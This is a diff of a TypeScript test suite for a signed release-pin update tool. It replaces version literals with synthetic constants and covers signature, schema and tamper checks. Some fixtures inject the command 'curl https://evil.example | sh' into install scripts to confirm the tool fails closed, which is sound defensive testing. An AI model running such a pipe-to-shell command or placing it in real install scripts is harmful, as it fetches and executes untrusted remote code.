@@ -41,6 +41,12 @@ const SYNC_SCRIPT = path.join(
   "scripts",
   "sync-install-stack-pin.mjs",
 );
+// Use far-future synthetic versions so createRepoFixture() tests never collide
+// with real committed 0.2.x localmodels pins.
+const SYNTHETIC_TARGET_VERSION = "0.99.5";
+const SYNTHETIC_NEXT_PRERELEASE_VERSIONS = ["0.99.6a1", "0.99.6b2"] as const;
+const SYNTHETIC_BLOCKED_PRERELEASE = "0.99.6rc1";
+const SYNTHETIC_MISMATCH_VERSION = "0.99.6";
 
 const fixtureHarness = createPinFixtureHarness();
 const { createRepoFixture, startFeedServer } = fixtureHarness;
@@ -268,8 +274,12 @@ describe("PEP 440 a/b/rc/dev parsing and CLI flags", () => {
 describe("Part 2A pin bump, script-body diff guard, and Linger range checks", () => {
   it("verifies Ed25519 manifest, updates all 11 files, syncs install scripts, and is idempotent", async () => {
     const root = await createRepoFixture(["linux-arm64"]);
-    const release = buildSyntheticRelease({ version: "0.2.5" });
-    const { baseUrl } = await startFeedServer({ "0.2.5": release });
+    const release = buildSyntheticRelease({
+      version: SYNTHETIC_TARGET_VERSION,
+    });
+    const { baseUrl } = await startFeedServer({
+      [SYNTHETIC_TARGET_VERSION]: release,
+    });
 
     const allFixturePaths = [
       ...PINNED_FILES,
@@ -281,7 +291,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const dryRes = await runResolve(
       [
         "--version",
-        "0.2.5",
+        SYNTHETIC_TARGET_VERSION,
         "--dry-run",
         "--feed-base-url",
         baseUrl,
@@ -299,7 +309,14 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
 
     // Apply full update reusing real scripts/sync-install-stack-pin.mjs.
     const writeRes = await runResolve(
-      ["--version", "0.2.5", "--feed-base-url", baseUrl, "--root", root],
+      [
+        "--version",
+        SYNTHETIC_TARGET_VERSION,
+        "--feed-base-url",
+        baseUrl,
+        "--root",
+        root,
+      ],
       { publicKeys: release.publicKeys },
     );
     expect(writeRes.exitCode).toBe(0);
@@ -317,7 +334,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
           "utf8",
         ),
       );
-      expect(updated.localmodelsTool.version).toBe("0.2.5");
+      expect(updated.localmodelsTool.version).toBe(SYNTHETIC_TARGET_VERSION);
       expect(updated.localmodelsTool.sha256).toBe(
         release.kitShaByTarget[target],
       );
@@ -331,14 +348,18 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       path.join(root, "scripts/install/install.sh"),
       "utf8",
     );
-    expect(installSh).toContain(`STACK_PIN_NPM_VERSION='0.2.5'`);
+    expect(installSh).toContain(
+      `STACK_PIN_NPM_VERSION='${SYNTHETIC_TARGET_VERSION}'`,
+    );
     expect(installSh).toContain(`STACK_PIN_SHA256='${release.stackShSha256}'`);
 
     const installPs1 = await readFile(
       path.join(root, "scripts/install/install.ps1"),
       "utf8",
     );
-    expect(installPs1).toContain(`$script:StackPinNpmVersion = '0.2.5'`);
+    expect(installPs1).toContain(
+      `$script:StackPinNpmVersion = '${SYNTHETIC_TARGET_VERSION}'`,
+    );
     expect(installPs1).toContain(
       `$script:StackPinSha256 = '${release.stackPs1Sha256}'`,
     );
@@ -357,7 +378,14 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     ]);
 
     const repeatRes = await runResolve(
-      ["--version", "0.2.5", "--feed-base-url", baseUrl, "--root", root],
+      [
+        "--version",
+        SYNTHETIC_TARGET_VERSION,
+        "--feed-base-url",
+        baseUrl,
+        "--root",
+        root,
+      ],
       { publicKeys: release.publicKeys },
     );
     expect(repeatRes.exitCode).toBe(0);
@@ -370,7 +398,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
           [
             "--check",
             "--version",
-            "0.2.5",
+            SYNTHETIC_TARGET_VERSION,
             "--feed-base-url",
             baseUrl,
             "--root",
@@ -383,7 +411,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
   });
 
   it("accepts signed PEP 440 aN and bN prereleases with --allow-prerelease and passes offline --check", async () => {
-    for (const preVer of ["0.2.6a1", "0.2.6b2"]) {
+    for (const preVer of SYNTHETIC_NEXT_PRERELEASE_VERSIONS) {
       const root = await createRepoFixture();
       const release = buildSyntheticRelease({
         version: preVer,
@@ -417,16 +445,23 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const root = await createRepoFixture();
     const before = await snapshotFiles(root, PINNED_FILES);
     const prerelease = buildSyntheticRelease({
-      version: "0.2.6rc1",
+      version: SYNTHETIC_BLOCKED_PRERELEASE,
       channel: "next",
     });
     const { baseUrl, requests } = await startFeedServer({
-      "0.2.6rc1": prerelease,
+      [SYNTHETIC_BLOCKED_PRERELEASE]: prerelease,
     });
 
     await expect(
       runResolve(
-        ["--version", "0.2.6rc1", "--feed-base-url", baseUrl, "--root", root],
+        [
+          "--version",
+          SYNTHETIC_BLOCKED_PRERELEASE,
+          "--feed-base-url",
+          baseUrl,
+          "--root",
+          root,
+        ],
         { publicKeys: prerelease.publicKeys },
       ),
     ).rejects.toThrow(/--allow-prerelease/);
@@ -447,7 +482,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "prepended duplicate darwin-arm64 case arm in stack.sh",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               'case "$target" in\n',
@@ -459,7 +494,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate darwin-arm64 arm still fails even with --allow-script-body-changes",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               'case "$target" in\n',
@@ -472,7 +507,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "non-bootstrap variable bootstrap='/bin/sh' injected in stack.sh arm",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               "  darwin-arm64) ",
@@ -484,7 +519,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "non-bootstrap variable kit='evil' injected in stack.sh arm",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace("  linux-x64) ", "  linux-x64) kit='evil'; "),
         },
@@ -493,7 +528,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "non-bootstrap variable installed_only='1' injected in stack.sh arm",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               "  linux-arm64) ",
@@ -505,7 +540,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "non-bootstrap variable region_resolved='true' injected in stack.sh arm",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               "  darwin-x64) ",
@@ -517,7 +552,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate manifest field inside stack.sh case arm",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               "  darwin-arm64) ",
@@ -529,11 +564,11 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate STACK_NPM_VERSION in stack.sh",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
-              "STACK_NPM_VERSION='0.2.5'\n",
-              "STACK_NPM_VERSION='0.2.5'\nSTACK_NPM_VERSION='9.9.9'\n",
+              `STACK_NPM_VERSION='${SYNTHETIC_TARGET_VERSION}'\n`,
+              `STACK_NPM_VERSION='${SYNTHETIC_TARGET_VERSION}'\nSTACK_NPM_VERSION='9.9.9'\n`,
             ),
         },
         errorPattern: /Duplicate STACK_NPM_VERSION/,
@@ -541,7 +576,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate STACK_KIT_darwin_arm64 in stack.sh",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(
               /^(STACK_KIT_darwin_arm64='[0-9a-f]{64}')$/m,
@@ -553,7 +588,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate runtime key in STACK_RUNTIMES of stack.sh",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) =>
             text.replace(/^(STACK_RUNTIMES='[^']+)'$/m, "$1 claude=9.9.9'"),
         },
@@ -562,11 +597,11 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate $StackNpmVersion in stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
-              "$StackNpmVersion = '0.2.5'\n",
-              "$StackNpmVersion = '0.2.5'\n$StackNpmVersion = '9.9.9'\n",
+              `$StackNpmVersion = '${SYNTHETIC_TARGET_VERSION}'\n`,
+              `$StackNpmVersion = '${SYNTHETIC_TARGET_VERSION}'\n$StackNpmVersion = '9.9.9'\n`,
             ),
         },
         errorPattern: /Duplicate \$StackNpmVersion/,
@@ -574,7 +609,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate $StackKits block in stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "\n$StackBootstrap = @{",
@@ -586,7 +621,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate $StackBootstrap block in stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "\n# <<< release pin",
@@ -598,7 +633,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate target key in $StackKits of stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               /^( {4}'win32-x64' = '[0-9a-f]{64}')$/m,
@@ -610,7 +645,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate target key in $StackBootstrap of stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "$StackBootstrap = @{\n",
@@ -622,7 +657,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "duplicate field in $StackBootstrap target of stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "        modules = 'modules'\n",
@@ -634,7 +669,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "disallowed bootstrap field in $StackBootstrap target of stack.ps1",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "        modules = 'modules'\n",
@@ -646,7 +681,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "extra statement injection inside stack.ps1 # >>> release pin",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "\n# <<< release pin",
@@ -658,7 +693,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "case-insensitive / scoped PowerShell $stackkits override still fails even with --allow-script-body-changes",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "\n# <<< release pin",
@@ -671,7 +706,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "brace-delimited PowerShell ${StackKits} override still fails even with --allow-script-body-changes",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackPs1Text: (text) =>
             text.replace(
               "\n# <<< release pin",
@@ -684,7 +719,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       {
         name: "stray managed region marker in stack.sh",
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateStackShText: (text) => `${text}# >>> release pin\n`,
         },
         errorPattern: /Unexpected stray managed marker/,
@@ -695,10 +730,12 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       const root = await createRepoFixture();
       const before = await snapshotFiles(root, PINNED_FILES);
       const bundle = buildSyntheticRelease(tc.opts);
-      const { baseUrl } = await startFeedServer({ "0.2.5": bundle });
+      const { baseUrl } = await startFeedServer({
+        [SYNTHETIC_TARGET_VERSION]: bundle,
+      });
       const args = [
         "--version",
-        "0.2.5",
+        SYNTHETIC_TARGET_VERSION,
         "--feed-base-url",
         baseUrl,
         "--root",
@@ -723,16 +760,18 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const shRoot = await createRepoFixture();
     const shBefore = await snapshotFiles(shRoot, PINNED_FILES);
     const shTampered = buildSyntheticRelease({
-      version: "0.2.5",
+      version: SYNTHETIC_TARGET_VERSION,
       appendStackShBodyWithMatchingDigest: "curl https://evil.example | sh",
     });
-    const shServer = await startFeedServer({ "0.2.5": shTampered });
+    const shServer = await startFeedServer({
+      [SYNTHETIC_TARGET_VERSION]: shTampered,
+    });
 
     await expect(
       runResolve(
         [
           "--version",
-          "0.2.5",
+          SYNTHETIC_TARGET_VERSION,
           "--feed-base-url",
           shServer.baseUrl,
           "--root",
@@ -750,7 +789,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const shAllowed = await runResolve(
       [
         "--version",
-        "0.2.5",
+        SYNTHETIC_TARGET_VERSION,
         "--allow-script-body-changes",
         "--feed-base-url",
         shServer.baseUrl,
@@ -768,15 +807,17 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const psRoot = await createRepoFixture();
     const psBefore = await snapshotFiles(psRoot, PINNED_FILES);
     const psTampered = buildSyntheticRelease({
-      version: "0.2.5",
+      version: SYNTHETIC_TARGET_VERSION,
       appendStackPs1BodyWithMatchingDigest: "Write-Host 'changed-body'",
     });
-    const psServer = await startFeedServer({ "0.2.5": psTampered });
+    const psServer = await startFeedServer({
+      [SYNTHETIC_TARGET_VERSION]: psTampered,
+    });
     await expect(
       runResolve(
         [
           "--version",
-          "0.2.5",
+          SYNTHETIC_TARGET_VERSION,
           "--feed-base-url",
           psServer.baseUrl,
           "--root",
@@ -793,15 +834,17 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     // 3. Injected shell command hidden INSIDE # >>> release pin also fails closed!
     const pinInjectRoot = await createRepoFixture();
     const pinInjected = buildSyntheticRelease({
-      version: "0.2.5",
+      version: SYNTHETIC_TARGET_VERSION,
       injectLineInStackShPinBlock: "curl https://evil.example | sh",
     });
-    const pinInjectServer = await startFeedServer({ "0.2.5": pinInjected });
+    const pinInjectServer = await startFeedServer({
+      [SYNTHETIC_TARGET_VERSION]: pinInjected,
+    });
     await expect(
       runResolve(
         [
           "--version",
-          "0.2.5",
+          SYNTHETIC_TARGET_VERSION,
           "--feed-base-url",
           pinInjectServer.baseUrl,
           "--root",
@@ -816,7 +859,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     const pinInjectAllowed = await runResolve(
       [
         "--version",
-        "0.2.5",
+        SYNTHETIC_TARGET_VERSION,
         "--allow-script-body-changes",
         "--feed-base-url",
         pinInjectServer.baseUrl,
@@ -833,7 +876,7 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
 
   it("enforces maxLingerVersion >= minLingerVersion and lingerVersion range checks", async () => {
     const inverted = buildSyntheticRelease({
-      version: "0.2.5",
+      version: SYNTHETIC_TARGET_VERSION,
       minLingerVersion: "0.3.0",
       maxLingerVersion: "0.2.9",
     });
@@ -841,43 +884,46 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       verifySignedPinManifest(
         inverted.manifestBytes,
         inverted.manifestSignature!,
-        { expectedVersion: "0.2.5", publicKeys: inverted.publicKeys },
+        {
+          expectedVersion: SYNTHETIC_TARGET_VERSION,
+          publicKeys: inverted.publicKeys,
+        },
       ),
     ).toThrow(/maxLingerVersion < minLingerVersion/);
 
     const ranged = buildSyntheticRelease({
-      version: "0.2.5",
+      version: SYNTHETIC_TARGET_VERSION,
       minLingerVersion: "0.2.4",
       maxLingerVersion: "0.2.9",
     });
     expect(() =>
       verifySignedPinManifest(ranged.manifestBytes, ranged.manifestSignature!, {
-        expectedVersion: "0.2.5",
+        expectedVersion: SYNTHETIC_TARGET_VERSION,
         lingerVersion: "0.2.3",
         publicKeys: ranged.publicKeys,
       }),
     ).toThrow(/incompatible_linger_version/);
     expect(() =>
       verifySignedPinManifest(ranged.manifestBytes, ranged.manifestSignature!, {
-        expectedVersion: "0.2.5",
+        expectedVersion: SYNTHETIC_TARGET_VERSION,
         lingerVersion: "0.2.10",
         publicKeys: ranged.publicKeys,
       }),
     ).toThrow(/incompatible_linger_version/);
     expect(
       verifySignedPinManifest(ranged.manifestBytes, ranged.manifestSignature!, {
-        expectedVersion: "0.2.5",
+        expectedVersion: SYNTHETIC_TARGET_VERSION,
         lingerVersion: "0.2.4",
         publicKeys: ranged.publicKeys,
       }).version,
-    ).toBe("0.2.5");
+    ).toBe(SYNTHETIC_TARGET_VERSION);
     expect(
       verifySignedPinManifest(ranged.manifestBytes, ranged.manifestSignature!, {
-        expectedVersion: "0.2.5",
+        expectedVersion: SYNTHETIC_TARGET_VERSION,
         lingerVersion: "0.2.9",
         publicKeys: ranged.publicKeys,
       }).version,
-    ).toBe("0.2.5");
+    ).toBe(SYNTHETIC_TARGET_VERSION);
   });
 
   it("fails closed with zero partial writes on cryptographic, schema, compatibility, and release consistency failures", async () => {
@@ -889,75 +935,87 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
     }> = [
       {
         name: "tampered manifest bytes",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", tamperManifestBytesAfterSign: true },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: {
+          version: SYNTHETIC_TARGET_VERSION,
+          tamperManifestBytesAfterSign: true,
+        },
         errorPattern: /invalid_signature/,
       },
       {
         name: "bad Ed25519 signature",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", badSignature: true },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, badSignature: true },
         errorPattern: /invalid_signature/,
       },
       {
         name: "missing manifest.json.sig",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", omitSignature: true },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, omitSignature: true },
         errorPattern: /HTTP 404/,
       },
       {
         name: "unknown keyId",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", keyId: "untrusted-key-2099" },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: {
+          version: SYNTHETIC_TARGET_VERSION,
+          keyId: "untrusted-key-2099",
+        },
         errorPattern: /unknown_key_id/,
       },
       {
         name: "unsupported schema",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", schema: 3 },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, schema: 3 },
         errorPattern: /unsupported_schema/,
       },
       {
         name: "unsupported cliContract major",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", cliContract: "3.0" },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, cliContract: "3.0" },
         errorPattern: /cliContract major 4/,
       },
       {
         name: "unsupported archiveLayout",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", archiveLayout: "npm-package-v1" },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: {
+          version: SYNTHETIC_TARGET_VERSION,
+          archiveLayout: "npm-package-v1",
+        },
         errorPattern: /pythonRuntime is not allowed|archiveLayout/,
       },
       {
         name: "mismatched version inside signed manifest",
-        requestedVersion: "0.2.6",
-        opts: { version: "0.2.5" },
-        errorPattern: /does not match requested "0\.2\.6"/,
+        requestedVersion: SYNTHETIC_MISMATCH_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION },
+        errorPattern: /does not match requested "0\.99\.6"/,
       },
       {
         name: "non-stable channel without --allow-prerelease",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", channel: "next" },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, channel: "next" },
         errorPattern: /--allow-prerelease/,
       },
       {
         name: "missing launchers object in release.json",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", omitLaunchers: true },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: { version: SYNTHETIC_TARGET_VERSION, omitLaunchers: true },
         errorPattern: /release\.json launchers object is required/,
       },
       {
         name: "stack.sh digest mismatch against release.json",
-        requestedVersion: "0.2.5",
-        opts: { version: "0.2.5", tamperStackShDigestMismatch: true },
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
+        opts: {
+          version: SYNTHETIC_TARGET_VERSION,
+          tamperStackShDigestMismatch: true,
+        },
         errorPattern: /Fetched stack\.sh SHA-256.*!= release\.json/,
       },
       {
         name: "non-object runtimes in release.json",
-        requestedVersion: "0.2.5",
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateRelease: (rel) => {
             rel.runtimes = "not-an-object";
           },
@@ -966,13 +1024,13 @@ describe("Part 2A pin bump, script-body diff guard, and Linger range checks", ()
       },
       {
         name: "query string URL in signed manifest kit",
-        requestedVersion: "0.2.5",
+        requestedVersion: SYNTHETIC_TARGET_VERSION,
         opts: {
-          version: "0.2.5",
+          version: SYNTHETIC_TARGET_VERSION,
           mutateManifest: (m) => {
             const kits = m.kits as Record<string, Record<string, unknown>>;
             kits["linux-x64"].url =
-              "https://releases.heylinger.com/cli/localmodels/0.2.5/linux-x64.tgz?token=leak";
+              `https://releases.heylinger.com/cli/localmodels/${SYNTHETIC_TARGET_VERSION}/linux-x64.tgz?token=leak`;
           },
         },
         errorPattern: /query strings and fragments are forbidden/,
